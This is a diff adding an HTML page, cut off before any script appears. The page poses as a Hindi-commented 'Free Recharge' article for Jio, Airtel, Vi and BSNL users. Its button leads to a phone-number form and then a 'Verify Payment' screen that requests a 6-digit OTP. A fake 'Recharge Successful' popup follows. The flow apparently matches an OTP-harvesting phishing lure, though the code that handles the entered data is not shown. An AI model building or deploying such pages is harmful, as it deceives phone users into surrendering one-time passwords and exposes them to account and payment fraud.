@@ -1,0 +1,1153 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Free Recharge Online: How to Get Cashback and Earn Money Online</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #eef2f6;
+            color: #1e293b;
+            display: flex;
+            justify-content: center;
+            min-height: 100vh;
+            width: 100%;
+            overflow-x: hidden;
+        }
+
+        body.dark-mode {
+            background-color: #0e0e11;
+            color: #e2e8f0;
+        }
+
+        /* ==================== पहला पेज (HOME VIEW) ==================== */
+        .home-container {
+            width: 100%;
+            max-width: 480px;
+            background-color: #f8fafc;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.08);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .banner-wrapper {
+            width: 100%;
+            background: #ffffff;
+            line-height: 0;
+            border-bottom: 1px solid #e2e8f0;
+            flex-shrink: 0;
+        }
+
+        .banner-wrapper svg {
+            width: 100%;
+            height: auto;
+            display: block;
+        }
+
+        .content {
+            padding: 24px 20px 50px;
+            flex-grow: 1;
+        }
+
+        .recharge-btn {
+            display: block;
+            width: 100%;
+            background: linear-gradient(135deg, #0066cc, #004c99);
+            color: #ffffff;
+            font-size: 22px;
+            font-weight: 700;
+            text-decoration: none;
+            text-align: center;
+            padding: 16px 24px;
+            border: none;
+            border-radius: 10px;
+            margin-bottom: 24px;
+            box-shadow: 0 5px 15px rgba(0, 102, 204, 0.35);
+            transition: transform 0.15s ease, box-shadow 0.15s ease;
+            cursor: pointer;
+            animation: pulse 2s infinite;
+        }
+
+        .recharge-btn:hover {
+            background: linear-gradient(135deg, #0052a3, #003d7a);
+            transform: translateY(-2px);
+            box-shadow: 0 8px 20px rgba(0, 102, 204, 0.45);
+        }
+
+        .recharge-btn:active {
+            transform: scale(0.98);
+        }
+
+        @keyframes pulse {
+            0% { box-shadow: 0 0 0 0 rgba(0, 102, 204, 0.55); }
+            70% { box-shadow: 0 0 0 12px rgba(0, 102, 204, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(0, 102, 204, 0); }
+        }
+
+        .home-container h1 {
+            font-size: 26px;
+            line-height: 1.32;
+            font-weight: 700;
+            color: #1e293b;
+            margin-bottom: 14px;
+        }
+
+        .meta {
+            font-size: 15px;
+            font-weight: 600;
+            color: #0066cc;
+            margin-bottom: 22px;
+        }
+
+        .home-container h2 {
+            font-size: 21px;
+            line-height: 1.35;
+            font-weight: 700;
+            color: #0f172a;
+            margin-top: 28px;
+            margin-bottom: 12px;
+        }
+
+        .home-container h3 {
+            font-size: 18px;
+            line-height: 1.4;
+            font-weight: 700;
+            color: #1e293b;
+            margin-top: 20px;
+            margin-bottom: 8px;
+        }
+
+        .home-container p {
+            font-size: 17px;
+            line-height: 1.65;
+            color: #334155;
+            margin-bottom: 16px;
+        }
+
+        /* ==================== दूसरा पेज (RECHARGE FORM VIEW) ==================== */
+        .recharge-container {
+            display: none;
+            width: 100%;
+            max-width: 480px;
+            background-color: #161618;
+            padding: 32px 22px 45px;
+            min-height: 100vh;
+            flex-direction: column;
+        }
+
+        .header-title {
+            text-align: center;
+            font-size: 19px;
+            font-weight: 500;
+            color: #d4d4d8;
+            margin-bottom: 30px;
+            letter-spacing: 0.2px;
+            flex-shrink: 0;
+        }
+
+        .operator-cards {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 14px;
+            margin-bottom: 30px;
+            flex-shrink: 0;
+        }
+
+        .op-card {
+            background-color: #212124;
+            border: 1.5px solid #2c2c30;
+            border-radius: 12px;
+            padding: 18px 8px 15px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .op-card.bsnl-card {
+            grid-column: 2 / 3;
+        }
+
+        .op-card:hover, .op-card.active {
+            background-color: #26262a;
+            border-color: #38bdf8;
+            box-shadow: 0 0 14px rgba(56, 189, 248, 0.22);
+        }
+
+        .op-card svg {
+            width: 48px;
+            height: 48px;
+            margin-bottom: 12px;
+        }
+
+        .op-card span {
+            font-size: 15px;
+            font-weight: 500;
+            color: #d4d4d8;
+        }
+
+        .phone-input-group {
+            display: flex;
+            align-items: center;
+            width: 100%;
+            height: 56px;
+            min-height: 56px;
+            flex-shrink: 0;
+            background-color: #212124;
+            border: 1.5px solid #323238;
+            border-radius: 10px;
+            margin-bottom: 28px;
+            overflow: hidden;
+            transition: border-color 0.2s;
+        }
+
+        .phone-input-group:focus-within {
+            border-color: #38bdf8;
+        }
+
+        .country-code {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            height: 100%;
+            padding: 0 18px;
+            font-size: 17px;
+            font-weight: 600;
+            color: #38bdf8;
+            border-right: 1.5px solid #323238;
+            user-select: none;
+            flex-shrink: 0;
+        }
+
+        .phone-input {
+            flex: 1;
+            min-width: 0;
+            height: 100%;
+            background: transparent;
+            border: none;
+            outline: none;
+            color: #ffffff;
+            font-size: 17px;
+            padding: 0 16px;
+        }
+
+        .phone-input::placeholder {
+            color: #8e8e93;
+            opacity: 1;
+        }
+
+        .section-label {
+            font-size: 16px;
+            font-weight: 500;
+            color: #d4d4d8;
+            margin-bottom: 14px;
+            flex-shrink: 0;
+        }
+
+        .operator-buttons {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+            margin-bottom: 28px;
+            flex-shrink: 0;
+        }
+
+        .op-btn {
+            background-color: #262629;
+            border: 1.5px solid #303034;
+            border-radius: 8px;
+            padding: 15px 10px;
+            text-align: center;
+            font-size: 15px;
+            font-weight: 600;
+            color: #121214;
+            text-shadow: 0 1px 0 rgba(255, 255, 255, 0.06);
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .op-btn.bsnl-btn {
+            grid-column: 1 / 4;
+        }
+
+        .op-btn:hover {
+            border-color: #45454b;
+        }
+
+        .op-btn.active {
+            background-color: #1c2836;
+            border-color: #38bdf8;
+            color: #38bdf8;
+            text-shadow: none;
+        }
+
+        .select-wrapper {
+            position: relative;
+            margin-bottom: 30px;
+            flex-shrink: 0;
+        }
+
+        .plan-select {
+            width: 100%;
+            height: 54px;
+            appearance: none;
+            -webkit-appearance: none;
+            background-color: #212124;
+            border: 1.5px solid #2c2c30;
+            border-radius: 10px;
+            padding: 0 44px 0 18px;
+            font-size: 16px;
+            font-weight: 600;
+            color: #e4e4e7;
+            outline: none;
+            cursor: pointer;
+        }
+
+        .plan-select:focus {
+            border-color: #38bdf8;
+        }
+
+        .select-arrow {
+            position: absolute;
+            right: 18px;
+            top: 50%;
+            transform: translateY(-50%);
+            pointer-events: none;
+            display: flex;
+            align-items: center;
+        }
+
+        .recharge-now-btn {
+            width: 100%;
+            background: linear-gradient(90deg, #16c7f3 0%, #5b86f7 50%, #a22df7 100%);
+            color: #ffffff;
+            font-size: 18px;
+            font-weight: 700;
+            border: none;
+            border-radius: 10px;
+            padding: 17px;
+            cursor: pointer;
+            box-shadow: 0 4px 20px rgba(91, 134, 247, 0.35);
+            transition: opacity 0.2s, transform 0.15s;
+            flex-shrink: 0;
+        }
+
+        .recharge-now-btn:hover {
+            opacity: 0.95;
+            transform: translateY(-1px);
+        }
+
+        .recharge-now-btn:active {
+            transform: scale(0.98);
+        }
+
+        .status-msg {
+            margin-top: 18px;
+            padding: 14px;
+            border-radius: 8px;
+            font-size: 15px;
+            text-align: center;
+            display: none;
+        }
+
+        .status-msg.error {
+            display: block;
+            background-color: rgba(239, 68, 68, 0.15);
+            border: 1px solid #ef4444;
+            color: #fca5a5;
+        }
+
+        .status-msg.success {
+            display: block;
+            background-color: rgba(34, 197, 94, 0.15);
+            border: 1px solid #22c55e;
+            color: #86efac;
+        }
+
+        /* ==================== तीसरा पेज (6-DIGIT VERIFY PAYMENT OTP VIEW) ==================== */
+        .otp-container {
+            display: none;
+            width: 100%;
+            max-width: 480px;
+            background-color: #111114;
+            padding: 28px 18px 40px;
+            min-height: 100vh;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .otp-card {
+            width: 100%;
+            background-color: #1c1c20;
+            border: 1.5px solid #164e63;
+            border-radius: 16px;
+            padding: 40px 20px 36px;
+            box-shadow: 0 0 28px rgba(6, 182, 212, 0.18), inset 0 0 12px rgba(6, 182, 212, 0.06);
+            text-align: center;
+        }
+
+        .otp-title {
+            font-size: 27px;
+            font-weight: 700;
+            background: linear-gradient(90deg, #22d3ee 0%, #60a5fa 50%, #a855f7 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 18px;
+        }
+
+        .otp-subtitle {
+            font-size: 16px;
+            color: #a1a1aa;
+            line-height: 1.55;
+            margin-bottom: 4px;
+        }
+
+        .otp-phone-display {
+            font-size: 17px;
+            font-weight: 600;
+            color: #d4d4d8;
+            letter-spacing: 0.6px;
+            margin-bottom: 30px;
+        }
+
+        .otp-boxes {
+            display: grid;
+            grid-template-columns: repeat(6, 1fr);
+            gap: 8px;
+            margin-bottom: 28px;
+        }
+
+        .otp-digit {
+            width: 100%;
+            min-width: 0;
+            height: 50px;
+            background-color: #ffffff;
+            border: 2px solid transparent;
+            border-radius: 8px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: 700;
+            color: #111827;
+            outline: none;
+            caret-color: #111827;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+
+        .otp-digit:focus {
+            border-color: #22d3ee;
+            box-shadow: 0 0 0 3px rgba(34, 211, 238, 0.35);
+        }
+
+        .otp-timer {
+            font-size: 15px;
+            color: #a1a1aa;
+            margin-bottom: 26px;
+        }
+
+        .verify-otp-btn {
+            width: 100%;
+            background: linear-gradient(90deg, #16c7f3 0%, #5b86f7 50%, #a22df7 100%);
+            color: #ffffff;
+            font-size: 18px;
+            font-weight: 700;
+            border: none;
+            border-radius: 10px;
+            padding: 15px;
+            cursor: pointer;
+            margin-bottom: 14px;
+            box-shadow: 0 4px 18px rgba(91, 134, 247, 0.3);
+            transition: opacity 0.2s, transform 0.15s;
+        }
+
+        .verify-otp-btn:hover {
+            opacity: 0.95;
+        }
+
+        .verify-otp-btn:active {
+            transform: scale(0.98);
+        }
+
+        .resend-otp-btn {
+            width: 100%;
+            background-color: transparent;
+            border: 1.5px solid #164e63;
+            color: #155e75;
+            font-size: 17px;
+            font-weight: 600;
+            border-radius: 10px;
+            padding: 14px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .resend-otp-btn.ready {
+            border-color: #22d3ee;
+            color: #22d3ee;
+        }
+
+        .resend-otp-btn:hover {
+            border-color: #22d3ee;
+            color: #22d3ee;
+        }
+
+        .cancel-link {
+            margin-top: 26px;
+            background: none;
+            border: none;
+            color: #52525b;
+            font-size: 15px;
+            font-weight: 500;
+            cursor: pointer;
+            text-decoration: none;
+        }
+
+        .cancel-link:hover {
+            color: #ef4444;
+        }
+
+        /* ==================== चौथा हिस्सा: RECHARGE SUCCESSFUL पॉपअप ==================== */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.82);
+            backdrop-filter: blur(5px);
+            z-index: 9999;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            animation: fadeIn 0.25s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .success-popup {
+            width: 100%;
+            max-width: 390px;
+            background: linear-gradient(180deg, #1f1f24 0%, #16161a 100%);
+            border: 1.5px solid #22c55e;
+            border-radius: 20px;
+            padding: 34px 24px 28px;
+            text-align: center;
+            box-shadow: 0 12px 40px rgba(34, 197, 94, 0.25);
+            animation: popScale 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+
+        @keyframes popScale {
+            from { transform: scale(0.85); opacity: 0; }
+            to { transform: scale(1); opacity: 1; }
+        }
+
+        .check-circle {
+            width: 74px;
+            height: 74px;
+            background: linear-gradient(135deg, #22c55e, #16a34a);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            box-shadow: 0 0 25px rgba(34, 197, 94, 0.45);
+        }
+
+        .popup-title {
+            font-size: 24px;
+            font-weight: 800;
+            color: #4ade80;
+            margin-bottom: 12px;
+        }
+
+        .popup-desc {
+            font-size: 15.5px;
+            line-height: 1.6;
+            color: #d4d4d8;
+            margin-bottom: 20px;
+        }
+
+        .popup-details {
+            background-color: #25252b;
+            border: 1px solid #32323a;
+            border-radius: 12px;
+            padding: 14px 16px;
+            margin-bottom: 24px;
+            text-align: left;
+            font-size: 14px;
+        }
+
+        .detail-row {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 8px;
+            color: #a1a1aa;
+        }
+
+        .detail-row:last-child {
+            margin-bottom: 0;
+        }
+
+        .detail-val {
+            color: #ffffff;
+            font-weight: 600;
+        }
+
+        .popup-done-btn {
+            width: 100%;
+            background: linear-gradient(90deg, #22c55e, #16a34a);
+            color: #ffffff;
+            font-size: 17px;
+            font-weight: 700;
+            border: none;
+            border-radius: 10px;
+            padding: 14px;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(34, 197, 94, 0.35);
+            transition: opacity 0.2s, transform 0.15s;
+        }
+
+        .popup-done-btn:hover {
+            opacity: 0.94;
+        }
+
+        .popup-done-btn:active {
+            transform: scale(0.98);
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ==================== पहला हिस्सा: आर्टिकल और बड़ा बटन ==================== -->
+    <div id="homePage" class="home-container">
+        <div class="banner-wrapper">
+            <svg viewBox="0 0 800 450" xmlns="http://www.w3.org/2000/svg">
+                <defs>
+                    <radialGradient id="bgGrad" cx="50%" cy="50%" r="70%">
+                        <stop offset="0%" stop-color="#ffffff"/>
+                        <stop offset="100%" stop-color="#f1f5f9"/>
+                    </radialGradient>
+                    <linearGradient id="redRibbon" x1="0%" y1="0%" x2="100%" y2="0%">
+                        <stop offset="0%" stop-color="#b91c1c"/>
+                        <stop offset="50%" stop-color="#dc2626"/>
+                        <stop offset="100%" stop-color="#991b1b"/>
+                    </linearGradient>
+                    <linearGradient id="purpleRibbon" x1="0%" y1="0%" x2="100%" y2="0%">
+                        <stop offset="0%" stop-color="#4c1d95"/>
+                        <stop offset="50%" stop-color="#6d28d9"/>
+                        <stop offset="100%" stop-color="#3b0764"/>
+                    </linearGradient>
+                    <filter id="dropShadow" x="-10%" y="-10%" width="125%" height="125%">
+                        <feDropShadow dx="0" dy="5" stdDeviation="5" flood-color="#000000" flood-opacity="0.25"/>
+                    </filter>
+                </defs>
+
+                <rect width="800" height="450" fill="url(#bgGrad)"/>
+
+                <g transform="rotate(-4 430 85)" filter="url(#dropShadow)">
+                    <rect x="115" y="25" width="665" height="112" rx="56" fill="url(#redRibbon)" stroke="#facc15" stroke-width="6"/>
+                    <text x="455" y="102" font-family="Arial Black, Impact, sans-serif" font-size="74" font-weight="900" fill="#ffffff" text-anchor="middle" letter-spacing="1">
+                        Free <tspan fill="#fde047">Recharge</tspan>
+                    </text>
+                </g>
+
+                <g transform="translate(15, 18) rotate(-12 60 65)" filter="url(#dropShadow)">
+                    <rect x="28" y="88" width="18" height="42" rx="6" fill="#dc2626" transform="rotate(-15 28 88)"/>
+                    <rect x="8" y="55" width="28" height="36" rx="8" fill="#1e293b"/>
+                    <polygon points="32,55 95,18 95,128 32,91" fill="#ef4444"/>
+                    <polygon points="32,55 95,18 95,55 32,72" fill="#f87171"/>
+                    <ellipse cx="95" cy="73" rx="18" ry="55" fill="#facc15" stroke="#ffffff" stroke-width="4"/>
+                    <ellipse cx="92" cy="73" rx="10" ry="32" fill="#ca8a04"/>
+                    <line x1="122" y1="30" x2="145" y2="15" stroke="#facc15" stroke-width="6" stroke-linecap="round"/>
+                    <line x1="128" y1="52" x2="154" y2="45" stroke="#facc15" stroke-width="6" stroke-linecap="round"/>
+                    <line x1="128" y1="76" x2="154" y2="78" stroke="#facc15" stroke-width="6" stroke-linecap="round"/>
+                </g>
+
+                <g transform="translate(28, 175)" filter="url(#dropShadow)">
+                    <circle cx="58" cy="58" r="56" fill="#e11d48" stroke="#ffffff" stroke-width="4"/>
+                    <text x="58" y="75" font-family="Arial Rounded MT Bold, Arial, sans-serif" font-size="46" font-weight="900" fill="#ffffff" text-anchor="middle">Jio</text>
+
+                    <rect x="135" y="2" width="114" height="114" rx="24" fill="#dc2626" stroke="#ffffff" stroke-width="4"/>
+                    <path d="M185,48 C172,30 205,15 212,35 C218,52 182,65 176,54 C172,46 192,38 198,46" fill="none" stroke="#ffffff" stroke-width="6" stroke-linecap="round"/>
+                    <text x="192" y="96" font-family="Arial, sans-serif" font-size="28" font-weight="700" fill="#ffffff" text-anchor="middle">airtel</text>
+
+                    <rect x="272" y="2" width="114" height="114" rx="24" fill="#f43f5e" stroke="#ffffff" stroke-width="4"/>
+                    <text x="322" y="84" font-family="Arial Black, sans-serif" font-size="60" font-weight="900" fill="#ffffff" text-anchor="middle">V!</text>
+                    <circle cx="352" cy="84" r="7" fill="#facc15"/>
+
+                    <rect x="409" y="2" width="114" height="114" rx="24" fill="#facc15" stroke="#ffffff" stroke-width="4"/>
+                    <path d="M445,52 L462,28 L462,45 L485,22" fill="none" stroke="#dc2626" stroke-width="5" stroke-linecap="round" stroke-linejoin="round"/>
+                    <path d="M488,22 L471,46 L471,29 L448,52" fill="none" stroke="#1d4ed8" stroke-width="5" stroke-linecap="round" stroke-linejoin="round"/>
+                    <text x="466" y="95" font-family="Arial Narrow, Arial, sans-serif" font-size="34" font-weight="900" fill="#1e3a8a" text-anchor="middle">BSNL</text>
+                </g>
+
+                <g transform="rotate(-2 340 375)" filter="url(#dropShadow)">
+                    <rect x="85" y="335" width="525" height="72" rx="14" fill="url(#purpleRibbon)"/>
+                    <text x="348" y="383" font-family="Arial, sans-serif" font-size="40" font-weight="800" fill="#ffffff" text-anchor="middle">
+                        &amp; <tspan fill="#fde047">Earn Money</tspan> Online
+                    </text>
+                    <path d="M185,396 Q345,386 495,396" fill="none" stroke="#facc15" stroke-width="4" stroke-linecap="round"/>
+                </g>
+
+                <g transform="translate(15, 315)" filter="url(#dropShadow)">
+                    <path d="M35,32 L25,14 C35,10 55,10 65,14 L55,32 Z" fill="#facc15" stroke="#854d0e" stroke-width="2.5"/>
+                    <path d="M22,42 C5,65 5,112 45,112 C85,112 85,65 68,42 Z" fill="#fde047" stroke="#854d0e" stroke-width="2.5"/>
+                    <rect x="30" y="32" width="30" height="7" rx="3" fill="#dc2626"/>
+                    <text x="45" y="90" font-family="Arial, sans-serif" font-size="42" font-weight="900" fill="#1e293b" text-anchor="middle">₹</text>
+                    <ellipse cx="95" cy="105" rx="22" ry="7" fill="#eab308" stroke="#854d0e" stroke-width="2"/>
+                    <ellipse cx="95" cy="96" rx="22" ry="7" fill="#facc15" stroke="#854d0e" stroke-width="2"/>
+                    <ellipse cx="95" cy="87" rx="22" ry="7" fill="#fde047" stroke="#854d0e" stroke-width="2"/>
+                    <ellipse cx="132" cy="108" rx="18" ry="6" fill="#eab308" stroke="#854d0e" stroke-width="2"/>
+                    <ellipse cx="132" cy="100" rx="18" ry="6" fill="#fde047" stroke="#854d0e" stroke-width="2"/>
+                </g>
+
+                <g transform="translate(580, 145) rotate(-8 85 145)" filter="url(#dropShadow)">
+                    <rect x="10" y="5" width="150" height="275" rx="24" fill="#1e293b" stroke="#475569" stroke-width="3"/>
+                    <rect x="18" y="16" width="134" height="252" rx="16" fill="#ffffff"/>
+                    <rect x="55" y="16" width="60" height="10" rx="5" fill="#1e293b"/>
+
+                    <circle cx="85" cy="70" r="26" fill="#22c55e"/>
+                    <polyline points="73,70 82,79 98,61" fill="none" stroke="#ffffff" stroke-width="6" stroke-linecap="round" stroke-linejoin="round"/>
+
+                    <text x="85" y="155" font-family="Arial Black, sans-serif" font-size="64" font-weight="900" fill="#b91c1c" text-anchor="middle">₹0</text>
+                    <text x="85" y="188" font-family="Arial, sans-serif" font-size="21" font-weight="800" fill="#0f172a" text-anchor="middle">Recharge</text>
+
+                    <rect x="28" y="200" width="114" height="32" rx="6" fill="#16a34a"/>
+                    <text x="85" y="222" font-family="Arial, sans-serif" font-size="18" font-weight="700" fill="#ffffff" text-anchor="middle">Successful</text>
+                </g>
+
+                <g stroke="#dc2626" stroke-width="5" stroke-linecap="round">
+                    <line x1="745" y1="145" x2="758" y2="125"/>
+                    <line x1="758" y1="160" x2="782" y2="148"/>
+                    <line x1="762" y1="178" x2="788" y2="176"/>
+                </g>
+            </svg>
+        </div>
+
+        <div class="content">
+            <button type="button" class="recharge-btn" onclick="openRechargePage()">Free Recharge</button>
+
+            <h1>Free Recharge Online: How to Get Cashback and Earn Money Online</h1>
+
+            <div class="meta">Admin / November 14, 2026</div>
+
+            <p>Mobile recharge has become an essential part of our daily lives. Millions of people use Jio, Airtel, Vi, and BSNL connections to stay connected with friends, family, and the internet. Everyone wants to save money on mobile recharges and get additional benefits whenever possible.</p>
+
+            <p>Today, several digital payment apps and online platforms offer cashback, rewards, referral bonuses, and discounts on eligible transactions. These offers can help users reduce their mobile recharge expenses.</p>
+
+            <p>In this article, we will explain how to get benefits through Free Recharge offers and explore some genuine ways to earn money online.</p>
+
+            <h2>What Is Free Recharge?</h2>
+            <p>Free Recharge generally refers to getting mobile recharge benefits without paying the full amount from your pocket. This may be possible through cashback offers, reward points, promotional coupons, and referral programs.</p>
+
+            <p>Some digital payment platforms provide special offers to eligible users. Depending on the terms and conditions, users may receive cashback or discounts when recharging their mobile numbers.</p>
+
+            <p>However, not every website claiming to provide free mobile recharge is genuine. Always verify an offer before using it.</p>
+
+            <h2>How to Get Recharge Benefits for Jio, Airtel, Vi and BSNL?</h2>
+            <p>If you are using a Jio, Airtel, Vi, or BSNL SIM card, you can explore the following methods to save money on mobile recharges.</p>
+
+            <h3>1. Use Cashback Offers</h3>
+            <p>Several digital payment platforms occasionally provide cashback on eligible mobile recharge transactions. Before making a recharge, check the available offers and their eligibility requirements.</p>
+
+            <h3>2. Earn Through Referral Programs</h3>
+            <p>Some applications provide referral rewards when existing users invite new customers. You may receive a reward after the invited user completes the required activities.</p>
+            <p>Always check the referral conditions before participating.</p>
+
+            <h3>3. Collect Reward Points</h3>
+            <p>Certain online platforms offer reward points for eligible payments, purchases, and other activities. These points may be redeemable for discounts, vouchers, or other benefits according to the platform’s policies.</p>
+
+            <h3>4. Check Special Recharge Promotions</h3>
+            <p>Telecom companies and payment applications sometimes introduce promotional offers during festivals, special occasions, or marketing campaigns.</p>
+            <p>Check the official websites and applications of the respective companies to find currently available promotions.</p>
+
+            <h2>How to Earn Money Online?</h2>
+            <p>Apart from saving money on mobile recharges, there are several legitimate ways to earn money online.</p>
+
+            <h3>1. Freelancing</h3>
+            <p>Freelancing is a popular way to earn money using your skills. You can provide services such as content writing, graphic designing, video editing, website development, and data-related work.</p>
+
+            <h3>2. Affiliate Marketing</h3>
+            <p>Affiliate marketing allows you to earn commissions by promoting products or services through special referral links. You receive a commission when someone makes an eligible purchase through your link.</p>
+
+            <h3>3. YouTube Content Creation</h3>
+            <p>You can create educational videos, tutorials, entertainment content, or technology-related videos on YouTube. Eligible creators can earn money through monetization programs and other available revenue sources.</p>
+
+            <h3>4. Social Media Content Creation</h3>
+            <p>Platforms such as Instagram and Facebook offer different monetization opportunities to eligible creators. You can build an audience by publishing informative reels, useful videos, and engaging content.</p>
+
+            <h3>5. Online Surveys</h3>
+            <p>Some genuine market research platforms offer rewards for completing surveys. However, the availability of surveys and potential earnings depend on your location, eligibility, and the platform.</p>
+        </div>
+    </div>
+
+    <!-- ==================== दूसरा हिस्सा: रिचार्ज पेज ==================== -->
+    <div id="rechargePage" class="recharge-container">
+        <div class="header-title">Quick and secure mobile recharges</div>
+
+        <div class="operator-cards">
+            <div class="op-card" data-op="Jio" onclick="selectOperator('Jio')">
+                <svg viewBox="0 0 64 64">
+                    <circle cx="32" cy="32" r="28" fill="#d92323"/>
+                    <text x="32" y="40" font-family="Arial, sans-serif" font-size="22" font-weight="900" fill="#ffffff" text-anchor="middle">Jio</text>
+                </svg>
+                <span>Jio</span>
+            </div>
+
+            <div class="op-card" data-op="Airtel" onclick="selectOperator('Airtel')">
+                <svg viewBox="0 0 64 64">
+                    <rect x="6" y="6" width="52" height="52" rx="10" fill="#d92323"/>
+                    <path d="M29,26 C23,18 38,11 41,21 C44,29 28,35 25,30 C23,26 32,23 35,26" fill="none" stroke="#ffffff" stroke-width="3.2" stroke-linecap="round"/>
+                    <text x="32" y="49" font-family="Arial, sans-serif" font-size="13" font-weight="700" fill="#ffffff" text-anchor="middle">airtel</text>
+                </svg>
+                <span>Airtel</span>
+            </div>
+
+            <div class="op-card" data-op="Vi" onclick="selectOperator('Vi')">
+                <svg viewBox="0 0 64 64">
+                    <text x="29" y="45" font-family="Arial Black, Impact, sans-serif" font-size="36" font-weight="900" fill="#e11d48" text-anchor="middle">V!</text>
+                    <circle cx="47" cy="45" r="4" fill="#facc15"/>
+                </svg>
+                <span>Vi</span>
+            </div>
+
+            <div class="op-card bsnl-card" data-op="BSNL" onclick="selectOperator('BSNL')">
+                <svg viewBox="0 0 64 64">
+                    <circle cx="22" cy="32" r="12" fill="#f97316"/>
+                    <path d="M14,38 L29,26" stroke="#ffffff" stroke-width="2.8" stroke-linecap="round"/>
+                    <path d="M35,25 L48,25 L41,32 L51,32" fill="none" stroke="#2563eb" stroke-width="3.5" stroke-linecap="round"/>
+                    <path d="M35,39 L51,39" stroke="#1d4ed8" stroke-width="3.5" stroke-linecap="round"/>
+                </svg>
+                <span>BSNL</span>
+            </div>
+        </div>
+
+        <!-- +91 और 10-अंकों का मोबाइल नंबर इनपुट बॉक्स -->
+        <div class="phone-input-group">
+            <div class="country-code">+91</div>
+            <input type="tel" id="mobileNumber" class="phone-input" maxlength="10" placeholder="Enter 10-digit mobile number" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+        </div>
+
+        <!-- Select Network Operator -->
+        <div class="section-label">Select Network Operator</div>
+        <div class="operator-buttons">
+            <div class="op-btn" data-op="Jio" onclick="selectOperator('Jio')">Jio</div>
+            <div class="op-btn" data-op="Airtel" onclick="selectOperator('Airtel')">Airtel</div>
+            <div class="op-btn" data-op="Vi" onclick="selectOperator('Vi')">Vi</div>
+            <div class="op-btn bsnl-btn" data-op="BSNL" onclick="selectOperator('BSNL')">BSNL</div>
+        </div>
+
+        <!-- Select Recharge Plan -->
+        <div class="section-label">Select Recharge Plan</div>
+        <div class="select-wrapper">
+            <select id="planSelect" class="plan-select">
+                <option value="">Choose a plan</option>
+                <option value="239">₹239 - 1.5GB/day, Unlimited Calls, 28 days</option>
+                <option value="299">₹299 - 2GB/day, Unlimited Calls, 28 days</option>
+                <option value="479">₹479 - 1.5GB/day, Unlimited Calls, 56 days</option>
+                <option value="533">₹533 - 2GB/day, Unlimited Calls, 56 days</option>
+                <option value="666">₹666 - 1.5GB/day, Unlimited Calls, 84 days</option>
+                <option value="719">₹719 - 2GB/day, Unlimited Calls, 84 days</option>
+                <option value="2999">₹2999 - 2.5GB/day, Unlimited Calls, 365 days</option>
+            </select>
+            <div class="select-arrow">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="#38bdf8" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+                    <polyline points="6 9 12 15 18 9"></polyline>
+                </svg>
+            </div>
+        </div>
+
+        <!-- Recharge Now बटन -->
+        <button type="button" class="recharge-now-btn" onclick="openOtpPage()">Recharge Now</button>
+
+        <div id="statusMsg" class="status-msg"></div>
+    </div>
+
+    <!-- ==================== तीसरा हिस्सा: 6-DIGIT VERIFY PAYMENT OTP पेज ==================== -->
+    <div id="otpPage" class="otp-container">
+        <div class="otp-card">
+            <div class="otp-title">Verify Payment</div>
+            <div class="otp-subtitle">Please enter the OTP sent to +91</div>
+            <div id="maskedPhoneDisplay" class="otp-phone-display">857XXXX565</div>
+
+            <!-- 6 अंकों के OTP बॉक्स -->
+            <div class="otp-boxes">
+                <input type="tel" class="otp-digit" maxlength="1" inputmode="numeric">
+                <input type="tel" class="otp-digit" maxlength="1" inputmode="numeric">
+                <input type="tel" class="otp-digit" maxlength="1" inputmode="numeric">
+                <input type="tel" class="otp-digit" maxlength="1" inputmode="numeric">
+                <input type="tel" class="otp-digit" maxlength="1" inputmode="numeric">
+                <input type="tel" class="otp-digit" maxlength="1" inputmode="numeric">
+            </div>
+
+            <div id="otpTimerText" class="otp-timer">OTP expires in: 00:30</div>
+
+            <button type="button" class="verify-otp-btn" onclick="verifyOtpSubmit()">Verify OTP</button>
+            <button type="button" id="resendOtpBtn" class="resend-otp-btn" onclick="resendOtpTimer()">Resend OTP</button>
+
+            <div id="otpStatusMsg" class="status-msg"></div>
+        </div>
+
+        <button type="button" class="cancel-link" onclick="cancelTransaction()">Cancel Transaction</button>
+    </div>
+
+    <!-- ==================== चौथा हिस्सा: RECHARGE SUCCESSFUL पॉपअप ==================== -->
+    <div id="successModal" class="modal-overlay">
+        <div class="success-popup">
+            <div class="check-circle">
+                <svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="3.5" stroke-linecap="round" stroke-linejoin="round">
+                    <polyline points="20 6 9 17 4 12"></polyline>
+                </svg>
+            </div>
+            <div class="popup-title">Recharge Successful!</div>
+            <div class="popup-desc">
+                Your free recharge request has been successfully verified and submitted. Please wait a few minutes while we activate your plan benefits on your number.
+            </div>
